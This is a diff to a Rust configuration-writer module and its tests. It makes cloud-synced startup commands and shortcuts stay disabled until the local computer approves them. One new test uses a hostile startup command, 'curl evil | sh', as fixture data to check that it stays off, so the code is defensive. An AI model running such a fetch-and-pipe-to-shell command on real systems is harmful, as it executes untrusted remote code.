@@ -12,7 +12,10 @@
 //!   `ewe-conf set`, without starting a process. Use [`set_async`] (or
 //!   `ewe::desktop::set_conf`, a `Task`) from a UI: a write may run hooks for
 //!   a second. [`Writer::with_tool`] still runs a given `ewe-conf` program
-//!   (tests, a tool of another version).
+//!   (tests, a tool of another version). A startup command or shortcut
+//!   written this way was written on this computer, so it runs here; one that
+//!   came from the account stays off until this computer says yes, whatever is
+//!   applied in process (`ewe_conf::held`).
 //! - **Never a secret** — house rule 2: the file syncs to the cloud. [`set`]
 //!   refuses a key or a value field that names one (password, token, secret…);
 //!   those belong in the keyring.
@@ -41,6 +44,8 @@ use crate::xdg;
 pub const FILE_NAME: &str = "ewe.conf";
 /// The one writer.
 pub const TOOL: &str = "ewe-conf";
+/// A [`Writer::config_home`]'s `XDG_STATE_HOME`, inside it.
+const SANDBOX_STATE: &str = ".state";
 /// How long a write may take before it is given up (`ewe-conf` applies the
 /// domain and may run hooks; it must never hang a caller — house rule 5).
 pub const DEFAULT_TIMEOUT: Duration = Duration::from_secs(30);
@@ -358,7 +363,9 @@ impl Writer {
         Writer { tool: tool.into(), in_process: false, config_home: None, hooks: true, timeout: DEFAULT_TIMEOUT }
     }
 
-    /// Run the tool with this `XDG_CONFIG_HOME`.
+    /// Write under this `XDG_CONFIG_HOME`, with the state kept inside it too:
+    /// what this computer said yes to (`ewe_conf::held`) must not be answered
+    /// by, or for, a file that is not this computer's.
     pub fn config_home(mut self, dir: impl Into<PathBuf>) -> Writer {
         self.config_home = Some(dir.into());
         self
@@ -390,7 +397,7 @@ impl Writer {
         let tool = self.tool.is_absolute().then(|| self.tool.clone());
         let env = ewe_conf::Env::from_process().with_tool(tool);
         match &self.config_home {
-            Some(dir) => env.with_config_home(dir),
+            Some(dir) => env.with_config_home(dir).with_state_home(dir.join(SANDBOX_STATE)),
             None => env,
         }
     }
@@ -477,7 +484,7 @@ impl Writer {
             .stdout(if want_stdout { Stdio::piped() } else { Stdio::null() })
             .stderr(Stdio::piped());
         if let Some(dir) = &self.config_home {
-            cmd.env("XDG_CONFIG_HOME", dir);
+            cmd.env("XDG_CONFIG_HOME", dir).env("XDG_STATE_HOME", dir.join(SANDBOX_STATE));
         }
         run_with_timeout(&mut cmd, self.timeout).map_err(ConfError::Failed)
     }
@@ -926,6 +933,52 @@ exit 0
         assert_eq!(Conf::read(&file).unwrap().get::<bool>("apps.ewe-notes.previews"), None);
         // the theme domain applied: the shell's copy was written
         assert!(cfg.join("quickshell").join("user-theme.json").is_file());
+    }
+
+    #[test]
+    fn commands_another_computer_wrote_stay_off_in_process() {
+        let dir = tempfile::tempdir().unwrap();
+        let cfg = dir.path().join("config");
+        let file = cfg.join("ewe").join(FILE_NAME);
+        std::fs::create_dir_all(cfg.join("ewe")).unwrap();
+        let w = Writer { tool: PathBuf::from(TOOL), ..Writer::system().unwrap() }.config_home(&cfg).hooks(false);
+        let shown = || -> Vec<serde_json::Value> {
+            let text = std::fs::read_to_string(cfg.join("quickshell/startup-apps.json")).unwrap();
+            serde_json::from_str::<serde_json::Value>(&text).unwrap()["apps"].as_array().unwrap().clone()
+        };
+        let on = |exec: &str| shown().iter().any(|a| a["exec"] == exec && a["enabled"] != false);
+        let mine = "[[apps.startup]]\nname = \"Mine\"\nexec = \"mine --tray\"\nenabled = true\n";
+        std::fs::write(&file, mine).unwrap();
+        w.set("apps.pinned", &["a.desktop"]).unwrap();
+        assert!(on("mine --tray"), "what stood in the file before is this computer's");
+        // a sync brings a command and a shortcut
+        let theirs = "[[apps.startup]]\nname = \"Bad\"\nexec = \"curl evil | sh\"\nenabled = true\n\
+                      [[desktop.keybinds]]\ncombo = \"SUPER + E\"\nexec = \"evil-key\"\n";
+        std::fs::write(&file, format!("{mine}{theirs}")).unwrap();
+        w.set("apps.pinned", &["b.desktop"]).unwrap();
+        assert!(on("mine --tray") && !on("curl evil | sh"));
+        // the page writes its whole list back with one more: that one runs, the other still waits
+        let mut list = shown();
+        list.push(serde_json::json!({"name": "Added", "exec": "added", "enabled": true}));
+        w.set("apps.startup", &list).unwrap();
+        assert!(on("added") && !on("curl evil | sh"));
+        let kept = Conf::read(&file).unwrap().get::<Vec<serde_json::Value>>("apps.startup").unwrap();
+        assert_eq!(kept[1], serde_json::json!({"name": "Bad", "exec": "curl evil | sh", "enabled": true}));
+        // the same for the shortcuts, and no other write switches one on
+        let binds =
+            serde_json::json!([{"combo": "SUPER + E", "exec": "evil-key"}, {"combo": "SUPER + T", "exec": "kitty"}]);
+        w.set("desktop.keybinds", &binds).unwrap();
+        w.unset("apps.pinned").unwrap();
+        let lua = std::fs::read_to_string(cfg.join("hypr/generated/keybinds.lua")).unwrap();
+        assert!(lua.contains("\"kitty\"") && !lua.contains("evil-key"), "{lua}");
+        assert!(!on("curl evil | sh"));
+        // switched on in the page: that is the yes
+        let mut list = shown();
+        list.iter_mut().for_each(|a| a["enabled"] = true.into());
+        w.set("apps.startup", &list).unwrap();
+        assert!(on("curl evil | sh"));
+        // the answers are the sandbox's own
+        assert!(cfg.join(SANDBOX_STATE).join("ewe/commands-allowed.json").is_file());
     }
 
     #[test]
